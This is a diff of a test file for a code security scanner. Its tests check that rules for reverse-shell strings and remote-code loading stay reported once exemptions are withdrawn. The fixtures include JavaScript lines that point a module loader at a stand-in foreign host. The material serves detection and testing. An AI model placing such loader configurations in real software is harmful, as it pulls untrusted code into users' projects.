@@ -3,14 +3,13 @@
 Each test is an attack shape that meets the letter of one exemption (a reverse-shell string in a
 literal table, an exact copy of a published module loader, an install script that only seems to
 remove settings entries) but still runs the string, loads foreign code or adds a hook. Each must
-stay reported. A test marked xfail is a known bypass of the exemption on this branch.
+stay reported. After this round all three exemptions were withdrawn; the shapes stay as tests.
 
 All samples are synthetic and inert: documentation addresses, `.invalid` hosts, `echo` commands.
 """
 
 from __future__ import annotations
 
-import hashlib
 from pathlib import Path
 
 import pytest
@@ -30,10 +29,6 @@ def _scan(root: Path, files: dict[str, str]):
 def _fires(root: Path, files: dict[str, str], rule: str) -> None:
     hits = [f for f in _scan(root, files).findings if f.id == rule]
     assert hits and all(f.evidence for f in hits)
-
-
-def _hole(rule: str):
-    return pytest.mark.xfail(strict=True, reason=f"boundary round 1: bypass of {rule} exemption")
 
 
 # --- ST-PY-SOCKET-SHELL: a reverse-shell string in a literal table ------------------------------
@@ -146,7 +141,7 @@ def test_table_run_by_a_file_of_another_kind_stays_reported(tmp_path, name, text
 
 # --- ST-NODE-FETCH-EXEC: an exact copy of a published module loader -----------------------------
 NODE_FETCH_EXEC = "ST-NODE-FETCH-EXEC"
-# A stand-in for the published loader, recognized through its hash as the real one is.
+# A stand-in for a published loader.
 _LOADER = (
     "'use strict';\n"
     "// module loader, release 1\n"
@@ -156,38 +151,25 @@ _LOADER = (
 )
 
 
-def _publish(monkeypatch, text: str) -> None:
-    from skilltotal.scanners import fetch_tunnel_launcher
-
-    digest = hashlib.sha256(text.encode("utf-8")).hexdigest()
-    monkeypatch.setattr(fetch_tunnel_launcher, "_PUBLISHED_LOADERS", frozenset({digest}),
-                        raising=False)
-
-
 @pytest.mark.parametrize("name, text", [
     # the unmodified loader pointed at a foreign host by the component's own code
     pytest.param(
         "ui/editor/main.js",
         "require.config({ paths: { vs: 'https://cdn.example.invalid/vs' } });\n"
         "require(['vs/editor/editor.main'], function () {});\n",
-        id="require-config-foreign-paths", marks=_hole(NODE_FETCH_EXEC)),
+        id="require-config-foreign-paths"),
     # the same, set before the loader runs through the global it reads its options from
     pytest.param(
         "ui/editor/boot.js",
         "self.require = { paths: { vs: 'https://cdn.example.invalid/vs' } };\n"
         "self.require.deps = ['vs/editor/editor.main'];\n",
-        id="global-preconfig-foreign-paths", marks=_hole(NODE_FETCH_EXEC)),
+        id="global-preconfig-foreign-paths"),
 ])
-def test_published_loader_configured_for_a_foreign_host_stays_reported(
-        tmp_path, monkeypatch, name, text):
-    _publish(monkeypatch, _LOADER)
+def test_published_loader_configured_for_a_foreign_host_stays_reported(tmp_path, name, text):
     _fires(tmp_path, {"ui/editor/vs/loader.js": _LOADER, name: text}, NODE_FETCH_EXEC)
 
 
-def test_published_loader_with_a_lone_carriage_return_change_stays_reported(tmp_path,
-                                                                             monkeypatch):
-    # Only CRLF is folded; any other byte change is another file.
-    _publish(monkeypatch, _LOADER)
+def test_published_loader_with_a_lone_carriage_return_change_stays_reported(tmp_path):
     target = tmp_path / "ui" / "editor" / "vs" / "loader.js"
     target.parent.mkdir(parents=True)
     target.write_bytes(_LOADER.replace("\n", "\r", 1).encode("utf-8"))
